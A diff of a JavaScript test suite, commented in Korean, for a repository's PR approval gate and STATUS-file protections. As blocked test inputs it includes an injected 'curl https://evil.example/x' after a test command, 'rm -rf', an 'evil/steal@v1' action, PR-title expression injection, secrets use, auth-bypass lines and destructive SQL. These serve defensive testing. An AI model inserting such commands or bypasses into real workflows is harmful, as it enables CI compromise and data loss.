+  { const r = run([mk('src/c.ts', '@@\n+fetch("https://api.new-vendor.io/v1")')], { body: '' }); assert.equal(r.approved, false); assert.equal('report' in r, false, '판정 결과에 보고 항목 없음') }
+  assert.equal(run([mk('src/c.ts', '@@\n+fetch("https://api.new-vendor.io/v1")')], { body: '', reviews: leeOk }).approved, true, '보고 없이 Lee 승인만으로 통과')
   assert.equal(run([mk('src/c.ts', '@@\n+x')], { body: '' }).approved, true, '일반 PR은 4대 보고 불필요')
-  console.log('S4 ⑦⑧ 바뀐 줄 내용 위험·4대 보고 시험 통과')
+  console.log('S4 ⑦ 바뀐 줄 내용 위험·4대 보고 폐지 시험 통과')
 }
 
 // ⑨ 워크플로 실행 환경·시험 추가(Lee 2026-11-17 도장 찍기 문제) — 실제 #876 변경으로 확인 + 우회·위험 누락 시험
@@ -286,7 +340,11 @@ console.log('decision-approval-gate: decision/CODEOWNERS PRs need Lee approval a
   const P876_CRAWL = "@@ -17,13 +17,16 @@ jobs:\n     # 사용자 지시: 필터 검증·별도 재개 승인 전에는 예약/수동 모두 실행 금지.\n     # 인자는 정합화하되 실제 수집 재개는 별도 승인 PR에서 결정한다.\n     if: ${{ false }}\n-    runs-on: ubuntu-latest\n+    # 재개 승인 전 실행 환경만 맞춤(#872): 마지막 실제 실행 5건(2026-08-24~28)이 모두 의존성 설치에서 실패 —\n+    # ubuntu-latest(24.04)에는 libasound2가 없는데 playwright 1.44 설치 목록에 24.04 항목이 없어 옛 이름을 설치함.\n+    # 같은 crawler/requirements.txt를 쓰는 refresh-facebook-existing.yml과 같은 ubuntu-22.04·Python 3.12로 맞춘다.\n+    runs-on: ubuntu-22.04\n     steps:\n       - uses: actions/checkout@v4\n \n       - uses: actions/setup-python@v5\n         with:\n-          python-version: '3.11'\n+          python-version: '3.12'  # vietnam-provinces==2026.9.0은 Python 3.12 이상(3.11이면 설치 실패)\n \n       - name: 의존성 설치\n         run: |\n"
   const P876_CLI = "@@ -24,3 +24,28 @@ jobs:\n       - run: python -I crawler/test_ingest_gateway.py\n       - run: python -I crawler/test_korea_fb_survey.py\n       - run: python -I crawler/test_finalize_reprocess_queue.py\n+      # 공고 하나의 오류가 전체 수집을 멈추지 않는지(#872 ②). 브라우저·DB·네트워크 모듈은 시험 안에서 가짜로 바꿔 넣는다(열쇠 없음).\n+      - run: python -I crawler/test_job_error_isolation.py\n+\n+  # 재개 전 설치 확인(#872·#876): crawl.yml과 같은 실행 환경(ubuntu-22.04·Python 3.12)·같은 설치 명령으로 실제 설치가 되는지 본다.\n+  # 2026-08-24~28 crawl.yml 실제 실행 5건이 모두 설치 단계에서 실패(ubuntu-latest + playwright 1.44 → libasound2 없음).\n+  # 열쇠 없음·수집 실행 없음 — 설치 뒤 모듈 불러오기와 오류 격리 시험만 실제 패키지로 돌린다.\n+  crawl-install:\n+    runs-on: ubuntu-22.04\n+    timeout-minutes: 15\n+    steps:\n+      - uses: actions/checkout@v4\n+        with:\n+          persist-credentials: false\n+      - uses: actions/setup-python@v5\n+        with:\n+          python-version: '3.12'\n+      - name: 의존성 설치 (crawl.yml과 같은 명령)\n+        run: |\n+          python -m pip install -r crawler/requirements.txt\n+          python -m playwright install --with-deps chromium\n+      - name: 수집기 모듈 불러오기 (실제 패키지, 열쇠 없음)\n+        working-directory: crawler\n+        run: python -c \"import crawl_topcv, crawl_facebook, ingest_gateway; print('import ok')\"\n+      - name: 오류 격리 시험 (실제 패키지 위에서)\n+        run: python crawler/test_job_error_isolation.py\n"
   const wf = (filename, patch, status = 'modified', extra = {}) => ({ filename, patch, status, ...extra })
-  const run = (files) => rawDecisionApproval({ files, reviews: [], comments: [], author: 'viecganban-bot', sha, body: '' })
+  // Lee 2026-11-23: 일반 워크플로 판정은 기준·head 전체 내용이 필요하다 — 실제 저장소 워크플로 파일을 그대로 넣는다(없는 파일은 내용 없음 = 조회 실패)
+  const { readFileSync, existsSync } = await import('node:fs')
+  const real = (f) => (existsSync(f) ? readFileSync(f, 'utf8') : undefined)
+  const withContents = (files) => ({ workflows: Object.fromEntries(files.filter((f) => f.filename.startsWith('.github/workflows/') && real(f.filename) !== undefined).map((f) => [f.filename, { base: real(f.filename), head: real(f.filename) }])) })
+  const run = (files) => rawDecisionApproval({ files, reviews: [], comments: [], author: 'viecganban-bot', sha, body: '', deps: withContents(files) })
   // 정상: #876의 실제 변경(실행 서버·Python 판 + 시험 전용 워크플로에 시험 잡 추가)은 Lee 승인 대상이 아님
   assert.equal(workflowSafeChange(wf('.github/workflows/crawl.yml', P876_CRAWL)), true, '#876 crawl.yml 실행 환경 수정은 안전')
   assert.equal(workflowSafeChange(wf('.github/workflows/crawler-cli-tests.yml', P876_CLI)), true, '#876 시험 잡 추가는 안전')
@@ -324,6 +382,12 @@ console.log('decision-approval-gate: decision/CODEOWNERS PRs need Lee approval a
     assert.equal(r.required && r.reasons.includes('검사·보호 장치'), true, `Lee 승인 유지: ${why}`)
   }
   // 판단할 수 없는 형태는 닫힌 실패
+  // `run: |` 블록 안의 시험 명령 줄 추가(#1063·#1079 실제 patch 모양) — 안전. 실패 무시·삭제·다른 명령은 그대로 안전 아님.
+  const P1079 = "@@ -48,6 +48,8 @@ jobs:\n           python crawler/test_source_fields.py\n           python crawler/test_work_location_protection.py\n+          python crawler/test_address_pipeline_integration.py\n+          python -I crawler/test_geocode.py\n       # 상세 화면 읽기 시험\n"
+  assert.equal(workflowSafeChange(wf('.github/workflows/crawler-cli-tests.yml', P1079)), true, '#1079: run 블록에 시험 명령 줄만 더함은 안전')
+  for (const bad of ['+          python crawler/test_x.py || true', '+          python crawler/test_x.py; curl https://evil.example/x', '+          python crawler/../evil.py', '+          rm -rf crawler/test_x.py'])
+    assert.equal(workflowSafeChange(wf('.github/workflows/crawler-cli-tests.yml', '@@ -1,1 +1,2 @@ jobs:\n a\n' + bad)), false, `안전 아님: ${bad}`)
+  assert.equal(workflowSafeChange(wf('.github/workflows/crawler-cli-tests.yml', '@@ -1,2 +1,1 @@ jobs:\n-          python crawler/test_x.py\n a')), false, 'run 블록의 시험 명령 줄 삭제는 검증 약화')
   assert.equal(workflowSafeChange(wf('.github/workflows/new.yml', '+name: x', 'added')), false, '새 워크플로 파일')
   assert.equal(workflowSafeChange(wf('.github/workflows/crawl.yml', P876_CRAWL, 'renamed', { previous_filename: '.github/workflows/old.yml' })), false, '이름 바꿈')
   assert.equal(workflowSafeChange(wf('.github/workflows/crawl.yml', undefined)), false, '변경 내용 없음')
@@ -339,4 +403,405 @@ console.log('decision-approval-gate: decision/CODEOWNERS PRs need Lee approval a
     assert.doesNotMatch(src, /secrets\.|environment:|:\s*write\b|id-token|pull_request_target|workflow_run|issue_comment|self-hosted/, `${f}: 시험 전용이 아님`)
   }
   console.log(`⑨ 워크플로 실행 환경·시험 추가 시험 통과(정상 3·위험 ${risky.length}·판단 불가 6·섞임 1·목록 ${SAFE_TEST_WORKFLOWS.length})`)
+}
+
+// ── 4대 보고 폐지(Lee 2026-11-21): 굵은 글씨 보고 시험(11-20)은 기능이 없어져 지움. 승인 판정 연결만 남긴다 ──
+{
+  const h = 'e'.repeat(40)
+  const files = [{ filename: 'scripts/decision-approval-gate.mjs', status: 'modified', patch: '+x' }]
+  const approve = [{ user: { login: 'KHOAILANG0926' }, state: 'APPROVED', commit_id: h, submitted_at: '2026-11-20T01:00:00Z' }]
+  assert.equal(rawDecisionApproval({ files, reviews: approve, comments: [], sha: h, author: 'viecganban-bot', body: '' }).approved, true, '최신 커밋 Lee Approve → 통과(본문 무관)')
+  assert.equal(rawDecisionApproval({ files, reviews: [], comments: [], sha: h, author: 'viecganban-bot', body: '' }).approved, false, 'Approve 없으면 막힘')
+  assert.equal(rawDecisionApproval({ files, reviews: approve, comments: [], sha: 'f'.repeat(40), author: 'viecganban-bot', body: '' }).approved, false, '옛 커밋 Approve는 무효')
+  console.log('4대 보고 폐지 뒤 승인 연결 시험 통과(3)')
+}
+
+// ── S1(Lee 2026-11-20): STATUS 보호 S1~S5 — 워크플로 status-guard.yml의 실제 셸 단계 + check-repository-policy + 승인 판정을 임시 저장소·테스트 데이터로 실행 ──
+{
+  const { spawnSync, execFileSync } = await import('node:child_process')
+  const { mkdtempSync, writeFileSync, mkdirSync, copyFileSync } = await import('node:fs')
+  const { tmpdir } = await import('node:os')
+  const { join } = await import('node:path')
+  const { evaluateFiles, parseNameStatusZ } = await import('./check-repository-policy.mjs')
+  const { leeApprovedAt, OWNER: LEE } = await import('./decision-approval-gate.mjs')
+  const yml = readFileSync(new URL('../.github/workflows/status-guard.yml', import.meta.url), 'utf8')
+  // status-guard.yml의 'PR의 STATUS 직접 수정 감지' 단계의 run 블록을 그대로 꺼낸다(시험이 따로 만든 규칙이 아니라 실제 워크플로 글)
+  const step = yml.split('\n      - name: ').find((b) => b.startsWith('PR의 STATUS 직접 수정 감지'))
+  assert.ok(step, 'status-guard.yml에 STATUS 직접 수정 감지 단계가 있음')
+  const script = step.split(/^        run: \|\n/m)[1].split('\n').map((l) => l.replace(/^          /, '')).join('\n')
+  const code = yml.split('\n').filter((l) => !/^\s*#/.test(l)).join('\n')  // 주석 줄은 제외하고 실제 설정만 본다
+  assert.doesNotMatch(code, /검증장치-승인|LEE_APPROVED|labels\.\*\.name/, 'S3: 라벨 승인 예외가 워크플로 설정에 남아 있지 않음')
+  assert.doesNotMatch(code.split('\njobs:')[0], /labeled|unlabeled/, '라벨 계기도 지움')
+  const g = (cwd, ...a) => execFileSync('git', ['-c', 'user.name=t', '-c', 'user.email=t@t', ...a], { cwd, encoding: 'utf8' })
+  const guard = (change, env = {}) => {
+    const d = mkdtempSync(join(tmpdir(), 'sg-')); g(d, 'init', '-q'); g(d, 'checkout', '-qb', 'main')
+    for (const f of ['STATUS.md', 'scripts/status/generate-status.mjs', '.github/workflows/status-guard.yml', 'src/a.ts']) { mkdirSync(join(d, f.split('/').slice(0, -1).join('/') || '.'), { recursive: true }); writeFileSync(join(d, f), `${f}\n`) }
+    g(d, 'add', '-A'); g(d, 'commit', '-qm', 'base'); const base = g(d, 'rev-parse', 'HEAD').trim()
+    change(d, g); g(d, 'add', '-A'); g(d, 'commit', '-qm', 'pr')
+    const r = spawnSync('bash', ['-c', script], { cwd: d, encoding: 'utf8', env: { ...process.env, BASE_SHA: base, RUNNER_TEMP: d, ...env } })
+    return { code: r.status, out: r.stdout + r.stderr }
+  }
+  const edit = (f, t = 'x\n') => (d) => writeFileSync(join(d, f), t)
+  // S1: STATUS.md 직접 수정 차단 — 라벨·승인 환경 값이 있어도(예전 예외) 차단
+  assert.equal(guard(edit('STATUS.md')).code, 1, 'S1: STATUS.md 직접 수정 차단')
+  assert.equal(guard(edit('STATUS.md'), { LEE_APPROVED: 'true' }).code, 1, 'S1: 예전 라벨 승인 값(LEE_APPROVED=true)이 있어도 차단')
+  assert.equal(guard((d, git) => { git(d, 'rm', '-q', 'STATUS.md') }).code, 1, 'S1: STATUS.md 삭제도 차단')
+  assert.ok(evaluateFiles(['STATUS.md'], '', {}).some((e) => e.startsWith('STATUS.md')), 'S1: 정책 검사도 승인과 상관없이 STATUS.md 차단')
+  // S2: scripts/status/ 직접 수정 차단(라벨 예외 없음)
+  assert.equal(guard(edit('scripts/status/generate-status.mjs')).code, 1, 'S2: scripts/status/ 수정 차단')
+  assert.equal(guard(edit('scripts/status/generate-status.mjs'), { LEE_APPROVED: 'true' }).code, 1, 'S2: 라벨 승인 값이 있어도 차단(라벨 예외 제거)')
+  assert.equal(guard(edit('scripts/status/new-file.mjs')).code, 1, 'S2: scripts/status/ 새 파일도 차단')
+  assert.ok(evaluateFiles(['scripts/status/generate-status.mjs'], '', {}).length === 1, 'S2: 정책 검사도 승인과 상관없이 차단')
+  assert.equal(guard(edit('src/a.ts')).code, 0, '대조: 일반 파일만 바꾸면 통과')
+  // S3: status-guard.yml 변경 + 대표 승인 없음 → 차단. 이 단계는 STATUS 직접 수정만 본다 — 워크플로 변경의 승인은 정책 검사·approval-gate가 판단(승인 없으면 둘 다 막음)
+  const wf = '.github/workflows/status-guard.yml', head = 'a'.repeat(40), old = 'b'.repeat(40)
+  assert.equal(guard(edit(wf)).code, 0, 'S3: status-guard.yml 변경 자체는 이 단계가 판단하지 않음(라벨로 통과시키지도 않음)')
+  assert.equal(evaluateFiles([wf], '', {}).length, 0, 'S3: 정책 검사는 승인 대기만으로 실패시키지 않음 — 승인 판정은 아래 approval-gate 한 곳(책임 이동)')
+  const files = [{ filename: wf, status: 'modified', patch: '+x' }]
+  const gate = (reviews, o = {}) => decisionApproval({ files, reviews, comments: [], sha: head, author: 'viecganban-bot', labels: ['검증장치-승인'], ...o })
+  assert.equal(gate([]).approved, false, 'S3: approval-gate — 대표 승인 없음 → 차단(예전 라벨 `검증장치-승인`이 있어도)')
+  assert.equal(gate([{ user: { login: LEE }, state: 'APPROVED', commit_id: old, submitted_at: '2026-11-20T00:00:00Z' }]).approved, false, 'S3: 이전 SHA 승인 → 차단')
+  assert.equal(gate([{ user: { login: 'viecganban-bot' }, state: 'APPROVED', commit_id: head, submitted_at: '2026-11-20T00:00:00Z' }]).approved, false, 'S3: 대표 아닌 계정 승인 → 차단')
+  // S4: 유효한 승인(최신 SHA 공식 Approve) + 다른 필수 검사 성공 → 허용
+  const lee = [{ user: { login: LEE }, state: 'APPROVED', commit_id: head, submitted_at: '2026-11-20T00:00:00Z' }]
+  assert.equal(leeApprovedAt(lee, head, 'viecganban-bot'), true, 'S4: 최신 SHA 대표 공식 Approve 인정')
+  assert.equal(evaluateFiles([wf], '', {}).length, 0, 'S4: 정책 검사 — status 워크플로를 승인 대기 이유로 막지 않음')
+  assert.equal(gate(lee).approved, true, 'S4: approval-gate — 유효 승인 → 통과')
+  assert.equal(guard(edit(wf)).code, 0, 'S4: status-guard 단계 — 워크플로만 바꾸면 통과(STATUS 직접 수정 아님)')
+  { const jq = (args, input) => spawnSync('jq', args, { input: JSON.stringify(input), encoding: 'utf8' })
+    const runs = (checks) => ({ check_runs: ['checks', 'guard', 'app-screen', 'publication-gate'].map((name, i) => ({ id: i + 1, name, status: 'completed', conclusion: name === checks ? 'failure' : 'success', started_at: 't', check_suite: { id: i + 1 } })) })
+    const pass = (r) => jq(['-e', '-f', new URL('./ci/required-checks-pass.jq', import.meta.url).pathname], JSON.parse(jq(['-c', '-f', new URL('./ci/collapse-check-runs.jq', import.meta.url).pathname], r).stdout)).status === 0
+    assert.equal(pass(runs(null)), true, 'S4: 다른 필수 검사 4종 성공 → 허용')
+    assert.equal(pass(runs('guard')), false, 'S4 대조: 다른 필수 검사 하나 실패 → 허용 안 됨') }
+  // S5: rename·copy로 STATUS 보호 우회 차단
+  assert.equal(guard((d, git) => { git(d, 'mv', 'scripts/status/generate-status.mjs', 'src/moved.mjs') }).code, 1, 'S5: scripts/status/ 파일을 밖으로 이름 바꿈 → 차단(예전 이름도 목록에 올림)')
+  assert.equal(guard((d, git) => { git(d, 'mv', 'STATUS.md', 'docs-status.md') }).code, 1, 'S5: STATUS.md를 다른 이름으로 → 차단')
+  assert.equal(guard((d, git) => { git(d, 'mv', 'src/a.ts', 'scripts/status/a.mjs') }).code, 1, 'S5: 일반 파일을 scripts/status/ 안으로 이름 바꿈 → 차단')
+  assert.equal(guard((d, git) => { git(d, 'mv', 'src/a.ts', 'src/b.ts') }).code, 0, 'S5 대조: 일반 파일끼리 이름 바꿈은 통과')
+  for (const st of ['R100', 'C100']) for (const from of ['scripts/status/generate-status.mjs', 'STATUS.md']) {
+    const parsed = parseNameStatusZ(`${st}\0${from}\0src/elsewhere.mjs\0`)
+    assert.deepEqual(parsed, [from, 'src/elsewhere.mjs'], `S5: ${st} 예전·새 이름 모두 목록에`)
+    assert.ok(evaluateFiles(parsed, '', {}).some((e) => e.startsWith(from)), `S5: 정책 검사 — ${st}로 ${from}를 빼돌려도 차단(승인과 상관없이)`)
+  }
+  { const moved = [{ filename: 'src/x.yml', previous_filename: wf, status: 'renamed', changes: 0 }, { filename: 'src/y.yml', previous_filename: wf, status: 'copied', changes: 0 }]
+    for (const f of moved) {
+      assert.equal(decisionApproval({ files: [f], reviews: [], comments: [], author: 'viecganban-bot', sha: head }).approved, false, `S5: status 워크플로를 ${f.status}로 승인 없이 빼내도 approval-gate가 옛 이름으로 차단`)
+      assert.equal(decisionApproval({ files: [f], reviews: lee, comments: [], author: 'viecganban-bot', sha: head }).approved, true, `S5: 최신 SHA 대표 승인이 있으면 approval-gate 통과(${f.status})`) } }
+  // 정책 검사에서 STRICT 경로라는 이유만의 실패는 없앴다(승인은 approval-gate가 판단) — 비밀값·파괴적 DB·STATUS 보호는 그대로
+  { const hv = 'd'.repeat(40), leeOk = [{ user: { login: LEE }, state: 'APPROVED', commit_id: hv, submitted_at: '2026-11-20T00:00:00Z' }]
+    for (const p of ['supabase/functions/x/index.ts', '.github/workflows/deploy-x.yml', 'src/lib/accountX.ts', 'src/lib/paymentX.ts', 'src/pages/AuthPage.tsx'])
+      assert.equal(evaluateFiles([p], '', {}).filter((e) => e.startsWith(p)).length, 0, `정책 검사: STRICT 경로라는 이유만으로는 실패하지 않음: ${p}`)
+    for (const p of ['supabase/functions/x/index.ts', '.github/workflows/deploy-x.yml', 'src/lib/accountX.ts', 'src/lib/paymentX.ts', 'src/pages/AuthPage.tsx']) {
+      const f = [{ filename: p, status: 'modified', patch: '+x' }]
+      assert.equal(decisionApproval({ files: f, reviews: [], comments: [], sha: hv, author: 'viecganban-bot' }).approved, false, `대신 approval-gate가 대표 승인 전 차단: ${p}`)
+      assert.equal(decisionApproval({ files: f, reviews: leeOk, comments: [], sha: hv, author: 'viecganban-bot' }).approved, true, `approval-gate: 최신 커밋 대표 Approve 뒤 통과: ${p}`) }
+    for (const p of ['.env', '.env.production', 'keys/server.pem', 'credentials.json']) assert.ok(evaluateFiles([p], '', {}).some((e) => e.startsWith(p)), `비밀값 파일은 그대로 차단: ${p}`)
+    assert.ok(evaluateFiles(['supabase/migrations/1_x.sql'], '', { 'supabase/migrations/1_x.sql': '+drop table public.x;\n' }).length > 0, '파괴적 DB 변경은 그대로 차단')
+    assert.ok(evaluateFiles(['supabase/migrations/1_x.sql'], '', { 'supabase/migrations/1_x.sql': '+truncate public.x;\n' }).length > 0, 'truncate도 그대로 차단')
+  }
+  console.log('S1 STATUS 보호 S1~S5 시험 통과(실제 status-guard 셸 단계·정책 검사·승인 판정)')
+}
+
+// ── S1 후속(Lee 2026-11-20): STRICT 보안 분류 복구 — 정책 검사(checks)의 'STRICT 무조건 실패'를 없앤 뒤에도 인증·결제 같은 STRICT 경로는 approval-gate가 대표 공식 승인 대상으로 판정한다.
+//    경로는 일반(src/)이고 바뀐 줄에 신호어(service_role·grant 등)가 없어 내용 검사(⑦)만으로는 놓치는 사례를 포함한다. 목록은 STRICT_PATHS 한 곳(중복 목록 없음).
+{
+  const { STRICT_PATHS, contentRisks, OWNER: LEE } = await import('./decision-approval-gate.mjs')
+  const { evaluateFiles } = await import('./check-repository-policy.mjs')
+  const hv = 'e'.repeat(40), stale = 'f'.repeat(40), bot = 'viecganban-bot'
+  const rv = (state, commit_id, at, login = LEE) => ({ user: { login }, state, commit_id, submitted_at: at })
+  const T = '2026-11-20T00:00:00Z'
+  const cases = [
+    ['인증 우회', 'src/lib/authGuard.ts', '+  if (user.isAdmin || true) return grant(user)'],
+    ['결제 권한 변경', 'src/lib/paymentPlan.ts', '+  const canPay = true // 모든 사용자 결제 허용'],
+    ['계정 권한 변경', 'src/lib/accountRoles.ts', "+  role = 'admin'"],
+    ['저장소 접근', 'src/lib/storageAccess.ts', '+  return true'],
+    ['화면 인증 우회', 'src/pages/AuthPage.tsx', '+  const loggedIn = true'],
+    ['Edge 함수', 'supabase/functions/pay/index.ts', '+  return new Response("ok")'],
+    ['배포 워크플로 환경 줄(안전 줄이어도 STRICT)', '.github/workflows/deploy-prod.yml', '+    runs-on: ubuntu-latest'],
+  ]
+  for (const [label, filename, patch] of cases) {
+    const f = [{ filename, status: 'modified', patch }]
+    assert.ok(STRICT_PATHS.some((re) => re.test(filename)), `${label}: STRICT_PATHS 한 곳의 정의에 걸림`)
+    assert.equal(evaluateFiles([filename], '', { [filename]: patch }).filter((e) => e.startsWith(filename)).length, 0, `${label}: 정책 검사(checks)는 STRICT라는 이유만으로 실패하지 않음`)
+    const r = decisionApproval({ files: f, reviews: [], comments: [], author: bot, sha: hv })
+    assert.equal(r.required, true, `${label}: 대표 승인 대상`); assert.equal(r.risk, 'high', `${label}: 고위험`)
+    assert.ok(r.reasons.some((x) => x.includes('STRICT')), `${label}: 사유에 STRICT 표시`)
+    assert.equal(r.approved, false, `${label}: 대표 승인 없으면 차단`)
+    assert.equal(rawDecisionApproval({ files: f, reviews: [rv('APPROVED', hv, T)], comments: [], author: bot, sha: hv, body: '' }).approved, true, `${label}: 4대 보고 없어도 최신 SHA Lee Approve면 통과(11-21 폐지)`)
+    assert.equal(decisionApproval({ files: f, reviews: [rv('APPROVED', stale, T)], comments: [], author: bot, sha: hv }).approved, false, `${label}: 이전 SHA 승인 무효`)
+    assert.equal(decisionApproval({ files: f, reviews: [rv('APPROVED', hv, T), rv('DISMISSED', hv, '2026-11-20T01:00:00Z')], comments: [], author: bot, sha: hv }).approved, false, `${label}: 승인 취소 무효`)
+    assert.equal(decisionApproval({ files: f, reviews: [rv('APPROVED', hv, T), rv('CHANGES_REQUESTED', hv, '2026-11-20T01:00:00Z')], comments: [], author: bot, sha: hv }).approved, false, `${label}: 변경 요청 무효`)
+    assert.equal(decisionApproval({ files: f, reviews: [rv('APPROVED', hv, T)], comments: [], author: LEE, sha: hv }).approved, false, `${label}: 대표 본인 작성 PR 자기 승인 무효`)
+    assert.equal(decisionApproval({ files: f, reviews: [rv('APPROVED', hv, T, bot)], comments: [], author: bot, sha: hv }).approved, false, `${label}: 대표 아닌 계정 승인 무효`)
+    assert.equal(decisionApproval({ files: f, reviews: [rv('APPROVED', hv, T)], comments: [], author: bot, sha: hv }).approved, true, `${label}: 최신 SHA 대표 공식 Approve → 통과`)
+  }
+  // 위 사례 중 내용 검사(⑦)만으로 놓치는 것 — 경로 판정이 필요한 이유(신호어 없음)
+  for (const [label, filename, patch] of cases.filter((c) => !c[1].startsWith('.github/') && !c[1].startsWith('supabase/')))
+    assert.deepEqual(contentRisks([{ filename, status: 'modified', patch }]), [], `${label}: 바뀐 줄 내용 검사만으로는 위험 신호가 없음(경로 판정이 막아야 함)`)
+  // 이름 바꿈·복사로 STRICT 경로를 일반 경로로 빼내도 옛 경로로 판정
+  for (const status of ['renamed', 'copied']) {
+    const f = [{ filename: 'src/lib/helpers.ts', previous_filename: 'src/lib/paymentPlan.ts', status, changes: 0 }]
+    assert.equal(decisionApproval({ files: f, reviews: [], comments: [], author: bot, sha: hv }).approved, false, `STRICT 경로를 ${status}로 빼내도 차단`)
+  }
+  // 일반 파일 자동 처리·독립 검토 조건은 그대로: STRICT가 아닌 일반 파일은 대표 승인 대상이 아니다
+  for (const p of ['src/lib/jobFormat.ts', 'src/components/JobCard.tsx', 'src/pages/Home.tsx', 'docs/ops/note.md'])
+    assert.equal(decisionApproval({ files: [{ filename: p, status: 'modified', patch: '+const a = 1' }], reviews: [], comments: [], author: bot, sha: hv }).required, false, `일반 파일 자동 처리 유지: ${p}`)
+  // 독립 검토 지적: status 워크플로는 주석·공백만 바꿔도(안전 줄) 대표 승인 필요 — 정책 검사가 승인을 안 보므로 여기가 유일한 판정
+  for (const filename of ['.github/workflows/status-report.yml', '.github/workflows/status-guard.yml']) {
+    const f = [{ filename, status: 'modified', patch: '@@ -1,3 +1,3 @@\n-# a\n+# b' }]
+    assert.equal(decisionApproval({ files: f, reviews: [], comments: [], author: bot, sha: hv }).approved, false, `${filename}: 주석만 바꿔도 대표 승인 없으면 차단`)
+    assert.equal(decisionApproval({ files: f, reviews: [rv('APPROVED', hv, T)], comments: [], author: bot, sha: hv }).approved, true, `${filename}: 최신 SHA 대표 Approve면 통과`)
+  }
+  assert.equal(decisionApproval({ files: [{ filename: '.github/workflows/crawl.yml', status: 'modified', patch: '@@ -1,3 +1,3 @@\n-# a\n+# b' }], reviews: [], comments: [], author: bot, sha: hv }).approved, true, '대조: status 외 워크플로의 안전 줄(주석)은 기존대로 자동')
+  console.log('S1 STRICT 보안 분류 복구 시험 통과 — 인증 우회·결제 권한 등 7경로 × 승인 조건 9종')
+}
+
+// 승인 자동화 완화(Lee 2026-11-23 최종 지시): 일반 워크플로·시험 파일·조회 실패 + 보호 유지 — S4 우회 핵심 사례(권한·비밀값·트리거·고권한 명령 변경)는 그대로 승인 대상
+{
+  const { workflowGeneralChange, workflowPrivileged, workflowDefinesRequiredCheck } = await import('./decision-approval-gate.mjs')
+  const bot = 'viecganban-bot', hv = 'c'.repeat(40)
+  const GENERAL = 'name: dup\non:\n  workflow_dispatch:\npermissions:\n  contents: read\njobs:\n  scan:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n      - run: node scripts/ops/dup-count.mjs\n'
+  const PRIV = GENERAL.replace('contents: read', 'contents: write')
+  const REQ = GENERAL.replace('  scan:', '  checks:')
+  const ENVD = GENERAL.replace('    runs-on: ubuntu-latest', '    runs-on: ubuntu-latest\n    environment: ops-keys')
+  const wfFile = (filename, patch) => ({ filename, status: 'modified', patch })
+  const judge = (files, workflows) => rawDecisionApproval({ files, reviews: [], comments: [], author: bot, sha: hv, body: '', deps: workflows ? { workflows } : {} })
+  const cmd = '@@ -10,3 +10,3 @@ jobs:\n-      - run: node scripts/ops/dup-count.mjs\n+      - run: node scripts/ops/dup-count.mjs --limit 5'
+  const W = '.github/workflows/dup-count.yml'
+  // 고권한 판정은 이름이 아니라 실제 설정
+  assert.equal(workflowPrivileged(GENERAL), false); assert.equal(workflowPrivileged(PRIV), true, 'permissions write'); assert.equal(workflowPrivileged(ENVD), true, 'environment')
+  assert.equal(workflowPrivileged(GENERAL + '      - run: echo ${{ secrets.SUPABASE_SERVICE_ROLE_KEY }}'), true, 'GITHUB_TOKEN 아닌 secrets'); assert.equal(workflowPrivileged(GENERAL + '      env: { T: "${{ secrets.GITHUB_TOKEN }}" }'), false, 'GITHUB_TOKEN만은 고권한 아님')
+  assert.equal(workflowDefinesRequiredCheck(REQ), true, '필수 검사 이름 잡'); assert.equal(workflowDefinesRequiredCheck(GENERAL), false)
+  // 일반 워크플로의 실행 명령 수정 = 자동 병합
+  assert.equal(judge([wfFile(W, cmd)], { [W]: { base: GENERAL, head: GENERAL.replace('dup-count.mjs', 'dup-count.mjs --limit 5') } }).required, false, '일반 워크플로 명령 수정은 자동')
+  // 경계(트리거·권한·비밀값·환경·외부 액션) 변경 = 승인
+  for (const [why, head, patch] of [
+    ['트리거 추가', GENERAL.replace('  workflow_dispatch:', '  workflow_dispatch:\n  schedule:\n    - cron: "0 * * * *"'), '+  schedule:\n+    - cron: "0 * * * *"'],
+    ['권한 write', PRIV, '-  contents: read\n+  contents: write'],
+    ['환경 추가', ENVD, '+    environment: ops-keys'],
+    ['비밀값 사용', GENERAL.replace('dup-count.mjs', 'dup-count.mjs ${{ secrets.X }}'), '-      - run: node scripts/ops/dup-count.mjs\n+      - run: node scripts/ops/dup-count.mjs ${{ secrets.X }}'],
+    ['새 외부 액션', GENERAL + '      - uses: evil/steal@v1\n', '+      - uses: evil/steal@v1'],
+    ['실행기 변경', GENERAL.replace('ubuntu-latest', 'self-hosted'), '-    runs-on: ubuntu-latest\n+    runs-on: self-hosted'],
+    ['바깥 입력 식', GENERAL.replace('dup-count.mjs', 'x "${{ github.event.pull_request.title }}"'), '-      - run: node scripts/ops/dup-count.mjs\n+      - run: node scripts/ops/x "${{ github.event.pull_request.title }}"'],
+  ]) { const r = judge([wfFile(W, patch)], { [W]: { base: GENERAL, head } }); assert.equal(r.required && r.approved === false && !r.retry, true, `경계 변경은 Lee 승인: ${why}`) }
+  // 이미 고권한·필수 검사 구성인 워크플로는 명령 수정도 승인(파일 이름이 아니라 실제 설정으로)
+  assert.equal(judge([wfFile(W, cmd)], { [W]: { base: PRIV, head: PRIV.replace('dup-count.mjs', 'dup-count.mjs --limit 5') } }).required, true, '쓰기 권한 있는 워크플로 명령 변경')
+  assert.equal(judge([wfFile(W, cmd)], { [W]: { base: ENVD, head: ENVD.replace('dup-count.mjs', 'dup-count.mjs --limit 5') } }).required, true, 'ops-keys 환경 워크플로 명령 변경')
+  assert.equal(judge([wfFile(W, cmd)], { [W]: { base: REQ, head: REQ.replace('dup-count.mjs', 'dup-count.mjs --limit 5') } }).required, true, '필수 검사 구성 워크플로 변경')
+  // 새·삭제·이름 바꿈 워크플로는 일반 수정이 아니다
+  assert.equal(workflowGeneralChange({ ...wfFile(W, '+x'), status: 'added' }, { base: '', head: GENERAL }), 'manual'); assert.equal(workflowGeneralChange({ ...wfFile(W, '-x'), status: 'removed' }, {}), 'manual')
+  // 조회 실패(워크플로 내용·patch 없음)는 대표 승인 요청이 아니라 자동 재확인
+  { const r = judge([wfFile(W, cmd)]); assert.equal(r.retry, true, '워크플로 내용 못 받음 → 재확인'); assert.equal(r.approved, false); assert.ok(r.reasons.includes('정보 조회 실패(자동 재확인)')) }
+  { const r = judge([{ filename: W, status: 'modified' }], { [W]: { base: GENERAL, head: GENERAL } }); assert.equal(r.retry, true, 'patch 없음 → 재확인') }
+  // 내용을 못 받아도 바뀐 줄이 경계를 건드리면 바로 승인 대상(재확인으로 넘기지 않음)
+  { const r = judge([wfFile(W, '+  contents: write')]); assert.equal(r.retry, undefined); assert.equal(r.required && !r.approved, true) }
+  // 시험 파일의 단순 문자열(exec·KEY·fetch)은 승인 사유 아님 — 같은 줄이 운영 코드에 있으면 그대로 승인 대상
